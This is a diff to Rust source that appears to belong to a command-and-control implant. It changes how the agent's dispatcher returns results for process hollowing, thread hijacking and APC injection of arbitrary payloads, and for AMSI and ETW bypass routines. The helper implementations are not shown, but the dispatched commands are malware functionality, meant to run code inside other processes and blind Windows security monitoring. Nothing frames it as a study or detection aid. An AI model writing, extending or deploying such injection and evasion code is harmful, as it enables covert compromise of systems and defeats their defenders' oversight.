@@ -885,17 +885,17 @@ pub fn run(ctx: &Context, kind: &str, args: &Value) -> Outcome {
         "inject.hollow" => {
             let target = args.u64_or("target", 0) as u32;
             let payload = args.str_or("payload", "");
-            attested_answer(ctx, crate::migrate::hollow(target, payload.as_bytes()))
+            attested_answer(ctx, crate::migrate::hollow(target, payload.as_bytes()).map(|r| (r.text(), vec![])))
         },
         "inject.hijack" => {
             let thread = args.u64_or("thread", 0) as u32;
             let payload = args.str_or("payload", "");
-            attested_answer(ctx, crate::migrate::hijack(thread, payload.as_bytes()))
+            attested_answer(ctx, crate::migrate::hijack(thread, payload.as_bytes()).map(|r| (r.text(), vec![])))
         },
         "inject.apc" => {
             let thread = args.u64_or("thread", 0) as u32;
             let payload = args.str_or("payload", "");
-            attested_answer(ctx, crate::migrate::apc(thread, payload.as_bytes()))
+            attested_answer(ctx, crate::migrate::apc(thread, payload.as_bytes()).map(|r| (r.text(), vec![])))
         },
         "evasion.amsi" => attested_answer(ctx, crate::evasion::amsi_bypass().map(|s| (s, vec![]))),
         "evasion.etw" => attested_answer(ctx, crate::evasion::etw_bypass().map(|s| (s, vec![]))),
